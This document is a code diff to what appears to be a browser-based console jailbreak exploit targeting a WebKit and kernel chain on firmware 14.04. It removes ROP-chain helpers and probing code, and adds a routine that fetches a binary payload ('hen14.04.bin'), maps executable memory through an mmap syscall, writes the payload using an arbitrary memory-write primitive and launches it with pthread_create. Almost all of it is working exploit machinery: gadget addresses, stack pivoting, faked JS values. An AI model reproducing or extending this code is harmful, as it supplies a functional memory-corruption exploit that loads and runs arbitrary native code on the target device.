@@ -11,6 +11,8 @@ let passCount = 0,
 let armedEver = false;
 const params = new URLSearchParams(location.search);
 
+const HEN_1404_FILE = params.get("henfile") || "hen14.04.bin";
+
 const AUTOPROBE = params.get("autoprobe") === "1";
 const AUTOPROBE_KEY = "jb1404-autoprobe-mem";
 const AUTOPROBE_LAST = 5;
@@ -121,8 +123,6 @@ const SENT_HOME = (function () {
 })();
 
 const PROBE_MODE = params.get("probe") === "1";
-const STOP_BEFORE_DOUBLE = params.get("stop") === "beforedouble";
-
 const VERBOSE = params.get("verbose") === "1";
 const PROSE = [
   / -- /,
@@ -247,12 +247,11 @@ const SYS = {
 const JSVALUE_UNDEFINED = new int64(0x0a, 0xfffffff7);
 const keepAlive = [];
 let mainMf = null, mainOrig = null, mainArmed = false;
-let allDone = false, payloadRunning = false;
+let allDone = false;
 
 (async function () {
   if (SENT_HOME) return;
   let p = null;
-  let closeFd = null;
 
   try {
     const { key, off } = offsetsFor(navigator.userAgent);
@@ -322,9 +321,6 @@ let allDone = false, payloadRunning = false;
     const missing = NEED_K.filter((k) => off[k] === undefined);
     if (!check("kernel-table-present", missing.length === 0 || PROBE_MODE, "fw=" + fwKey + " missing=[" + missing.join(",") + "]")) return;
 
-    const KPATCH_FILE = OWN_KERNEL_STAGE ? "patchset.bin (afterglow)" : "patches/" + (off.kpatch || fwKey.replace(".", "") + ".bin");
-    const PAYLOAD_FILE = OWN_KERNEL_STAGE ? "hen.bin|goldhen.bin (per ?mode)" : off.payload || "payload.bin";
-
     const needPatch = OWN_KERNEL_STAGE ? [] : ["k_sysent_661", "k_jmp_rsi"].filter((k) => off[k] === undefined);
     if (!check("kpatch-table-present", !DO_PATCH || PROBE_MODE || needPatch.length === 0, "missing=[" + needPatch.join(",") + "]")) return;
 
@@ -387,37 +383,6 @@ let allDone = false, payloadRunning = false;
         " errFn=" + errorFn +
         " lkBase=" + libkernelBase
       );
-      const wkKeys = [
-        "wk_expm1_builtin",
-        "wk___imp___error",
-        "wk_POP_RDI_RET",
-        "wk_POP_RSI_RET",
-        "wk_POP_RDX_RET",
-        "wk_CSSFontFace_vtable",
-      ];
-      for (const k of wkKeys) {
-        const rva = off[k];
-        if (typeof rva === "number") {
-          try {
-            const addr = webkitBase.add32(rva);
-            const u32 = p.read4(addr);
-            mark(
-              "WK1404-PROBE",
-              k + "=0x" + rva.toString(16) +
-              " -> " + addr +
-              " u32=0x" + (u32 >>> 0).toString(16)
-            );
-          } catch (wkErr) {
-            mark(
-              "WK1404-PROBE",
-              k + "=0x" + rva.toString(16) +
-              " err=" + String(wkErr)
-            );
-          }
-        } else {
-          mark("WK1404-PROBE", k + "=undefined");
-        }
-      }
     }
 
     mark("BASES", "webkit=" + webkitBase + " libkernel=" + libkernelBase);
@@ -555,48 +520,67 @@ let allDone = false, payloadRunning = false;
       };
     }
 
-    function prepareMany(calls) {
-      const c = M, RET = G.POP_RDI_RET.add32(1);
-      const insts = [];
-      for (let k = 0; k < calls.length; ++k) {
-        const args = calls[k][1];
-        for (let i = 0; i < args.length; ++i) { insts.push(argGadget[i]); insts.push(args[i]); }
-        insts.push(calls[k][0]);
-        if ((args.length * 2 + 1) % 2 === 1) insts.push(RET);
-      }
-      insts.push(G.POP_RDI_RET, c.F, G.MOV_RDI_RAX_RET, G.POP_RAX_RET, JSVALUE_UNDEFINED, G.LEAVE_RET);
-      let at = 0x2000 - 8 * insts.length;
-      if (at < 0x40) throw new Error("prepareMany: " + calls.length + " does not fit");
-      if (((c.K.low + at) & 0xf) !== 0) at -= 8;
-      const bytes = new Uint8Array(8 * insts.length);
-      const bdv = new DataView(bytes.buffer);
-      for (let i = 0; i < insts.length; ++i) put(bdv, 8 * i, insts[i]);
-      keepAlive.push(bytes, bdv);
-      return { bytes: bytes, at: at, sp: c.K.add32(at) };
-    }
-
-    function runPrepared(prep) {
-      const c = M;
-      c.frameU8.fill(0);
-      c.stackU8.set(prep.bytes, prep.at);
-      put(c.pivotDv, off.pivot_view_sp, prep.sp);
-      const saved = p.read8(pivotCell);
-      p.write8(pivotCell, M.S);
-      Math.expm1(pivotObj);
-      p.write8(pivotCell, saved);
-      return {
-        lo: M.frameDv.getUint32(0, true),
-        hi: M.frameDv.getUint32(4, true),
-        i32: M.frameDv.getUint32(0, true) | 0,
-      };
-    }
-
     const sc = (num, ...a) => callAddr(stubAddr.get(num), a);
-    closeFd = (fd) => sc(SYS.close, fd).i32;
     function errno() {
       const r = callAddr(errorFn, []);
       const a = new int64(r.lo, r.hi);
       return a.hi === 0 && a.low === 0 ? -1 : p.read4(a) | 0;
+    }
+
+    async function runHen1404Bin() {
+      let blob = null;
+      try {
+        const res = await fetch(HEN_1404_FILE + "?t=" + Date.now(), { cache: "no-store" });
+        if (res.ok) blob = new Uint8Array(await res.arrayBuffer());
+      } catch (fetchErr) {
+        mark("HEN1404-READ", "file=" + HEN_1404_FILE + " fetch-err=" + String(fetchErr));
+        return false;
+      }
+
+      if (!blob || blob.length === 0) {
+        mark("HEN1404-READ", "file=" + HEN_1404_FILE + " empty-or-missing");
+        return false;
+      }
+
+      mark("HEN1404-READ", "file=" + HEN_1404_FILE + " bytes=" + blob.length);
+
+      const sz = (blob.length + 0x3fff) & ~0x3fff;
+      const m = sc(SYS.mmap, 0, sz, 7, 0x1002, -1, 0);
+      const entry = new int64(m.lo, m.hi);
+      const errCode = errno();
+
+      if (m.i32 === -1 || entry.hi >>> 0 === 0) {
+        // errno 12 = ENOMEM (no hay espacio suficiente en memoria)
+        const noMem = errCode === 12;
+        mark(
+          "HEN1404-EXEC",
+          noMem
+            ? "NO-MEM (ENOMEM=12) sz=0x" + sz.toString(16) + " -- memoria insuficiente para mapear " + HEN_1404_FILE
+            : "mmap-failed err=" + errCode + " sz=0x" + sz.toString(16)
+        );
+        return false;
+      }
+
+      for (let o = 0; o < blob.length; o += 8) {
+        let lo = 0, hi = 0;
+        for (let k = 0; k < 4; k++) lo |= (blob[o + k] || 0) << (8 * k);
+        for (let k = 0; k < 4; k++) hi |= (blob[o + 4 + k] || 0) << (8 * k);
+        p.write8(entry.add32(o), new int64(lo >>> 0, hi >>> 0));
+      }
+
+      const fn = p.read8(webkitBase.add32(off.wk___imp_pthread_create));
+      const expect = libkernelBase.add32(off.k_pthread_create);
+      if (fn.low !== expect.low || fn.hi !== expect.hi) {
+        mark("HEN1404-EXEC", "pthread_create-mismatch got=" + fn + " want=" + expect);
+        return false;
+      }
+
+      const thr = new ArrayBuffer(8);
+      keepAlive.push(thr);
+      new Uint8Array(thr).fill(0);
+      const rc = callAddr(expect, [bufAddr(thr), 0, entry, 0]).i32;
+      mark("HEN1404-EXEC", "file=" + HEN_1404_FILE + " entry=" + entry + " pthread_create=" + rc);
+      return rc === 0;
     }
 
     if (params.get("afterglow")) {
@@ -607,7 +591,6 @@ let allDone = false, payloadRunning = false;
           params: params, keepAlive: keepAlive, mark: mark, state: state,
           libkernelBase: libkernelBase, webkitBase: webkitBase,
           stubAddr: stubAddr, off: off,
-          prepareMany: prepareMany, runPrepared: runPrepared,
         };
         if (params.get("afterglow") === "probe") {
           ag.probeAfterglow(agCtx);
@@ -617,6 +600,11 @@ let allDone = false, payloadRunning = false;
       } catch (agError) {
         mark("AG-FAIL", agError && agError.message ? agError.message : String(agError));
       }
+
+      if (key === "14.04" || params.get("runhen1404") === "1") {
+        await runHen1404Bin();
+      }
+
       allDone = true;
       finishUI(true);
       try { history.replaceState(null, "", "index.html?afterglow=done"); } catch (e) {}
